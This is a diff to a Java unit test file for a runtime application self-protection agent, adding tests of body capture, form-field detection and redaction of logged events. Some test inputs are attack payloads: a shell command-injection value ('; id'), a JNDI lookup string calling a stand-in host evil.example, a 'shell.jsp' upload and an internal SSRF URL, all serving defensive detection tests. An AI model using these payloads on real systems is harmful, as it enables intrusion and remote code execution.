@@ -8,6 +8,8 @@ import static org.junit.jupiter.api.Assertions.assertThrows;
 import static org.junit.jupiter.api.Assertions.assertTrue;
 
 import io.ohmyrasp.agent.log.JsonEventLogger;
+import io.ohmyrasp.agent.model.Detection;
+import io.ohmyrasp.agent.model.RequestContext;
 import java.io.ByteArrayOutputStream;
 import java.io.PrintStream;
 import java.nio.charset.StandardCharsets;
@@ -42,7 +44,33 @@ final class OhMyRaspHooksRequestBodyTest {
   }
 
   /** A request with a body: its metadata comes from the public servlet method names, as on a container. */
-  public static final class BodyRequest {
+  @Test
+  void forwardedBodyReadPreservesTheDispatchAndItsFormFields() {
+    byte[] bytes = "section=balances".getBytes(StandardCharsets.UTF_8);
+    System.setProperty("ohmyrasp.block", "true");
+    OhMyRaspHooks.enterHttpRequest(new ForwardedReport(bytes.length), null);
+    try {
+      Object stream = new Object();
+      Object token = OhMyRaspHooks.enterBodyRead(stream);
+      assertTrue(token != null, "the application body read must reach the capture hook");
+      OhMyRaspHooks.exitBodyRead(bytes.length, token, bytes, 0);
+      var context = OhMyRaspHooks.currentRequest();
+      for (var view : List.of(context.withBodyParameters(), context.withOnlyBodyParameters())) {
+        assertEquals("FORWARD", view.dispatcherType());
+        assertEquals("/ctx/daily/../receipt", view.uri());
+        assertEquals(List.of("balances"), view.parameters().get("section"));
+      }
+    } finally {
+      OhMyRaspHooks.exitHttpRequest();
+    }
+  }
+
+  public static final class ForwardedReport extends BodyRequest {
+    ForwardedReport(long length) { super("/ctx/daily/../receipt", "application/x-www-form-urlencoded", length); }
+    public String getDispatcherType() { return "FORWARD"; }
+  }
+
+  public static class BodyRequest {
     private final String method;
     private final String path;
     private final String contentType;
@@ -130,8 +158,12 @@ final class OhMyRaspHooksRequestBodyTest {
   @Test
   void aFormTheContainerParsedCountsAsABody() {
     System.setProperty("ohmyrasp.block", "true");
-    OhMyRaspHooks.enterHttpRequest(new FormRequest(Map.of("note", new String[] {"hunter2-Secret"},
-        "cmd", new String[] {"127.0.0.1; id"})), new OhMyRaspHooksPolicyTest.FakeResponse());
+    FormRequest request = new FormRequest(Map.of("note", new String[] {"hunter2-Secret"},
+        "cmd", new String[] {"127.0.0.1; id"}));
+    OhMyRaspHooks.enterHttpRequest(request, new OhMyRaspHooksPolicyTest.FakeResponse());
+    OhMyRaspHooks.beforeParameterAccess(request);
+    request.getParameter("cmd");
+    OhMyRaspHooks.afterParameterAccess(new Object());
     assertThrows(OhMyRaspBlockException.class,
         () -> OhMyRaspHooks.beforeProcessBuilderStart(new ProcessBuilder("sh", "-c", "echo 127.0.0.1; id")));
     String recorded = eventText();
@@ -140,11 +172,11 @@ final class OhMyRaspHooksRequestBodyTest {
     assertFalse(recorded.contains("note"), recorded);
   }
 
-  /** The same for a rule that decides on the request as it enters and reports a copy with its match redacted. */
+  /** The same for a rule that decides on the form once it is asked for and reports a copy with its match redacted. */
   @Test
   void aRequestRulesFindingOnAParsedFormShowsNoOtherField() {
-    OhMyRaspHooks.enterHttpRequest(new FormRequest(Map.of("note", new String[] {"hunter2-Secret"},
-        "q", new String[] {"${jndi:ldap://evil.example/a}"})), new OhMyRaspHooksPolicyTest.FakeResponse());
+    enterAndAsk(new FormRequest(Map.of("note", new String[] {"hunter2-Secret"},
+        "q", new String[] {"${jndi:ldap://evil.example/a}"})));
     String recorded = eventText();
     assertTrue(recorded.contains("\"algorithm\":\"request_jndi_lookup\""), recorded);
     assertFalse(recorded.contains("hunter2"), recorded);
@@ -168,7 +200,7 @@ final class OhMyRaspHooksRequestBodyTest {
 
   private void assertNames(String field, String uri, Map<String, String[]> form, Map<String, String> headers) {
     events.reset();
-    OhMyRaspHooks.enterHttpRequest(new FormRequest(form) {
+    enterAndAsk(new FormRequest(form) {
       @Override public String getRequestURI() { return uri; }
       @Override public Enumeration<String> getHeaderNames() {
         List<String> names = new java.util.ArrayList<>(headers.keySet());
@@ -178,14 +210,38 @@ final class OhMyRaspHooksRequestBodyTest {
       @Override public String getHeader(String name) {
         return headers.containsKey(name) ? headers.get(name) : super.getHeader(name);
       }
-    }, new OhMyRaspHooksPolicyTest.FakeResponse());
+    });
     OhMyRaspHooks.exitHttpRequest();
     String recorded = eventText();
     assertTrue(recorded.contains("\"input_field\":\"" + field + "\""), recorded);
     assertFalse(recorded.contains("input_value"), recorded);
   }
 
-  /** A POST whose container parsed a form body: the parameters are not in the query string. */
+  /** Java8RequestBodyTest has the same. */
+  @Test
+  void anUploadIsNamedUntilTheFormItCameWithIsRead() {
+    FormRequest request = new FormRequest(Map.of("note", new String[] {"hunter2-Secret"}));
+    OhMyRaspHooks.enterHttpRequest(request, new OhMyRaspHooksPolicyTest.FakeResponse());
+    OhMyRaspHooks.beforeFileUpload("shell.jsp");
+    OhMyRaspHooks.exitHttpRequest();
+    assertTrue(eventText().contains("\"filename\":\"shell.jsp\""), eventText());
+
+    events.reset();
+    enterAndAsk(request);
+    OhMyRaspHooks.beforeFileUpload("shell.jsp");
+    assertTrue(eventText().contains("\"algorithm\":\"fileUpload_multipart_script\""), eventText());
+    assertFalse(eventText().contains("shell.jsp"), eventText());
+  }
+
+  /** The request enters, and the application asks for its parameters. */
+  static void enterAndAsk(FormRequest request) {
+    OhMyRaspHooks.enterHttpRequest(request, new OhMyRaspHooksPolicyTest.FakeResponse());
+    Object token = OhMyRaspHooks.beforeParameterAccess(request);
+    request.getParameterMap();
+    OhMyRaspHooks.afterParameterAccess(token);
+  }
+
+  /** A POST whose container parses a form body: the parameters are not in the query string. */
   public static class FormRequest {
     private final Map<String, String[]> parameters;
 
@@ -200,6 +256,11 @@ final class OhMyRaspHooksRequestBodyTest {
       Map<String, String[]> all = new java.util.LinkedHashMap<>(parameters);
       all.put("lang", new String[] {"en"});
       return all;
+    }
+    public String getParameter(String name) {
+      if ("lang".equals(name)) return "en";
+      String[] values = parameters.get(name);
+      return values == null || values.length == 0 ? null : values[0];
     }
     public Enumeration<String> getHeaderNames() { return Collections.enumeration(List.of("content-type")); }
     public String getHeader(String name) {
@@ -254,6 +315,26 @@ final class OhMyRaspHooksRequestBodyTest {
   }
 
   @Test
+  void bodyInspectionDoesNotInventAnEntryReceiptAfterPolicyChanges() {
+    byte[] body = "{\"report\":\"weekly\"}".getBytes(StandardCharsets.UTF_8);
+    var request = new AgentRequest("POST", "/admin/reports", "application/json", body.length, "nacos-server");
+    try {
+      OhMyRaspHooks.installPolicy(io.ohmyrasp.agent.policy.AgentPolicy.parse("""
+          {"rules":[{"algorithm":"request_internal_identity","action":"ignore"}]}
+          """), "reporting");
+      OhMyRaspHooks.enterHttpRequest(request, new OhMyRaspHooksPolicyTest.FakeResponse());
+      assertFalse(eventText().contains("request_internal_identity"), eventText());
+      OhMyRaspHooks.installPolicy(io.ohmyrasp.agent.policy.AgentPolicy.parse("""
+          {"rules":[{"algorithm":"request_internal_identity","action":"log"}]}
+          """), "reporting");
+      read(body);
+      assertTrue(eventText().contains("request_internal_identity"), eventText());
+    } finally {
+      OhMyRaspHooks.installPolicy(io.ohmyrasp.agent.policy.AgentPolicy.absent(), "");
+    }
+  }
+
+  @Test
   void aFindingTheRequestGivesWithoutItsBodyDoesNotHideTheBodysOwn() {
     // The request's own first finding (an internal identity on a control path) was the servlet entry's: before,
     // the body's run of the chain stopped at it and the body's later finding was never reported.
@@ -289,6 +370,41 @@ final class OhMyRaspHooksRequestBodyTest {
   }
 
   @Test
+  void fileOperationLabelsCannotSupplyOrOutrankAFormField() {
+    var form = new RequestContext("POST", "/reports", "",
+        Map.of("mode", List.of("copy"), "name", List.of("apr")), Map.of()).withFormBody();
+    var unrelated = Detection.log("writeFile", "writeFile_script", 90, "", form,
+        Map.of("path", "feb.war", "file_operation", "Files.copy"));
+    assertEquals(Map.of("operand", "writeFile, 7 chars"), OhMyRaspHooks.publicView(unrelated).details());
+
+    var selected = Detection.log("writeFile", "writeFile_script", 90, "", form,
+        Map.of("path", "apr.war", "file_operation", "Files.copy"));
+    assertEquals(Map.of("operand", "writeFile, 7 chars", "input_field", "name", "input_value", "apr"),
+        OhMyRaspHooks.publicView(selected).details());
+  }
+
+  @Test
+  void derivedMeasurementsDoNotIdentifyInputsOrSelectAnUnrelatedValue() {
+    var form = new RequestContext("POST", "/reports", "",
+        Map.of("draft", List.of("false"), "count", List.of("12"), "page", List.of("first", "12")),
+        Map.of()).withFormBody();
+    var metadata = Detection.log("expression", "expression_runtime", 90, "", form,
+        Map.of("requestControlled", "false", "expressionLength", "12"));
+    assertEquals(Map.of(), OhMyRaspHooks.publicView(metadata).details());
+
+    var named = Detection.log("request", "request_template_parameter", 90, "", form,
+        Map.of("parameter", "page", "valueLength", "12"));
+    assertEquals(Map.of("input_field", "page"), OhMyRaspHooks.publicView(named).details());
+  }
+
+  @Test
+  void fileOperationLabelsRemainAvailableWithoutARequestBody() {
+    var details = Map.of("path", "feb.war", "file_operation", "Files.copy");
+    var finding = Detection.log("writeFile", "writeFile_script", 90, "", RequestContext.empty(), details);
+    assertEquals(details, OhMyRaspHooks.publicView(finding).details());
+  }
+
+  @Test
   void aContextCarriedPastTheDispatchKeepsNoBody() {
     byte[] body = CANARY_BODY.getBytes(StandardCharsets.UTF_8);
     OhMyRaspHooks.enterHttpRequest(new BodyRequest("/app/ping", "application/json", body.length),
@@ -300,7 +416,7 @@ final class OhMyRaspHooksRequestBodyTest {
     assertEquals("", carried.body(), "the dispatch ended: the carried context dropped the body");
     assertNull(carried.bodySnapshot());
     assertTrue(carried.bodyDerived(), "an event of the carried operation is still built as on a request with a body");
-    var detection = io.ohmyrasp.agent.model.Detection.log("ssrf", "ssrf_userinput", 90, "SSRF to http://10.0.0.1/",
+    var detection = Detection.log("ssrf", "ssrf_userinput", 90, "SSRF to http://10.0.0.1/",
         carried, Map.of("url", "http://10.0.0.1/?q=hunter2-Secret"));
     var shown = OhMyRaspHooks.publicView(detection);
     assertFalse(shown.toString().contains("hunter2"), shown.toString());
